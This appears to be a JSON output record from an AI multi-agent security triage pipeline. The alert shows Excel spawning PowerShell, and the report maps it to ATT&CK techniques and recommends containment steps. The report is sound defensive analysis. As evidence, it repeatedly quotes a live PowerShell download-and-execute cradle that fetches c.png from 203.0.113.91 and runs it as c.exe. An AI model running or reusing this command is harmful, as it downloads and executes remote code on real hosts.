@@ -1,0 +1,368 @@
+{
+ "alert_id": "HOLD3-05",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v4",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: malicious_document, payload_download; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD3-05",
+  "severity": "high",
+  "summary": "Alert HOLD3-05 involves host WS-HR-27 where Microsoft Excel spawned PowerShell, which executed a download cradle using Invoke-WebRequest to fetch a file from external IP 203.0.113.91 to the user's temporary directory and immediately execute it.",
+  "claims": [
+   {
+    "text": "The alerting tool reported spreadsheet activity followed by PowerShell network activity.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Microsoft Excel (EXCEL.EXE) opened a workbook and spawned PowerShell (powershell.exe), which executed a command-line script utilizing Invoke-WebRequest to download a payload from http://203.0.113.91/c.png into the temporary directory as c.exe and executed it via Start-Process.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "PowerShell established an external network connection to IP address 203.0.113.91 on port 80.",
+    "evidence_ids": [
+     "LN-4",
+     "LN-6"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1059.001",
+    "name": "PowerShell",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-6",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-HR-27 from the network to prevent further lateral movement or payload execution.",
+   "Collect and preserve the spawned binary (c.exe) and the original workbook from host WS-HR-27 for static and dynamic analysis.",
+   "Hunt across other endpoints for similar Office-to-PowerShell parent-child execution chains and connections to external IP 203.0.113.91.",
+   "Review network boundary logs and proxy data for additional artifacts related to external IP 203.0.113.91.",
+   "Tune EDR detection rules to flag macro-enabled Office applications spawning command-line interpreters executing Invoke-WebRequest or download cradles."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-HR-27: 'Spreadsheet followed by PowerShell network activity'. Description: 'A workbook from email was opened, then PowerShell ran.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4310 powershell.exe, parent excel.exe (pid 4300): an Office application started a shell or script host (typical of malicious macros); command line 'powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\\\c.exe; Start-Process $env:TEMP\\\\c.exe\"'",
+    "tags": [
+     "malicious_document"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4310 powershell.exe: command downloads content from the network; command line 'powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\\\c.exe; Start-Process $env:TEMP\\\\c.exe\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4310 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE (pid 4300) as user CORP\\swhite; command line 'powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\\\c.exe; Start-Process $env:TEMP\\\\c.exe\"'; 1 connections to 203.0.113.91:80",
+    "tags": []
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 203.0.113.91:80 (no domain) x1 from pid [4310]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059.001 'PowerShell' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD3-05",
+  "severity": "high",
+  "summary": "Alert HOLD3-05 involves host WS-HR-27 where Microsoft Excel spawned PowerShell, which executed a download cradle using Invoke-WebRequest to fetch a file from external IP 203.0.113.91 to the user's temporary directory and immediately execute it.",
+  "claims": [
+   {
+    "text": "The alerting tool reported spreadsheet activity followed by PowerShell network activity.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Microsoft Excel (EXCEL.EXE) opened a workbook and spawned PowerShell (powershell.exe), which executed a command-line script utilizing Invoke-WebRequest to download a payload from http://203.0.113.91/c.png into the temporary directory as c.exe and executed it via Start-Process.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "PowerShell established an external network connection to IP address 203.0.113.91 on port 80.",
+    "evidence_ids": [
+     "LN-4",
+     "LN-6"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1059.001",
+    "name": "PowerShell",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-6",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-HR-27 from the network to prevent further lateral movement or payload execution.",
+   "Collect and preserve the spawned binary (c.exe) and the original workbook from host WS-HR-27 for static and dynamic analysis.",
+   "Hunt across other endpoints for similar Office-to-PowerShell parent-child execution chains and connections to external IP 203.0.113.91.",
+   "Review network boundary logs and proxy data for additional artifacts related to external IP 203.0.113.91.",
+   "Tune EDR detection rules to flag macro-enabled Office applications spawning command-line interpreters executing Invoke-WebRequest or download cradles."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-HR-27: 'Spreadsheet followed by PowerShell network activity'. Description: 'A workbook from email was opened, then PowerShell ran.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4310 powershell.exe, parent excel.exe (pid 4300): an Office application started a shell or script host (typical of malicious macros); command line 'powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\\\c.exe; Start-Process $env:TEMP\\\\c.exe\"'",
+    "tags": [
+     "malicious_document"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4310 powershell.exe: command downloads content from the network; command line 'powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\\\c.exe; Start-Process $env:TEMP\\\\c.exe\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4310 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE (pid 4300) as user CORP\\swhite; command line 'powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\\\c.exe; Start-Process $env:TEMP\\\\c.exe\"'; 1 connections to 203.0.113.91:80",
+    "tags": []
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 203.0.113.91:80 (no domain) x1 from pid [4310]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059.001 'PowerShell' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Analyze process tree, command lines, and network connections for alert HOLD3-05 on host WS-HR-27 where a workbook was opened and followed by PowerShell network activity."
+  },
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped because the alert has no file attached (file is null)."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map findings to MITRE ATT&CK techniques and check past alert history."
+  }
+ ],
+ "draft_severities": [
+  "high"
+ ],
+ "critic_history": [
+  {
+   "round": 0,
+   "severity": "high",
+   "verdict": "approve",
+   "issues": []
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "TI-1",
+  "TI-2",
+  "TI-3"
+ ],
+ "totals": {
+  "model_calls": 11,
+  "api_calls": 2,
+  "cached_calls": 9,
+  "tool_calls": 21,
+  "input_tokens": 31099,
+  "output_tokens": 3102,
+  "thinking_tokens": 0,
+  "total_tokens": 34201,
+  "estimated_cost_usd": 0.017084699999999998,
+  "wall_time_s": 14.603,
+  "rate_limit_wait_s": 0,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 1,
+  "reflection_tokens": 2255,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 1,
+   "critic": 1
+  }
+ }
+}
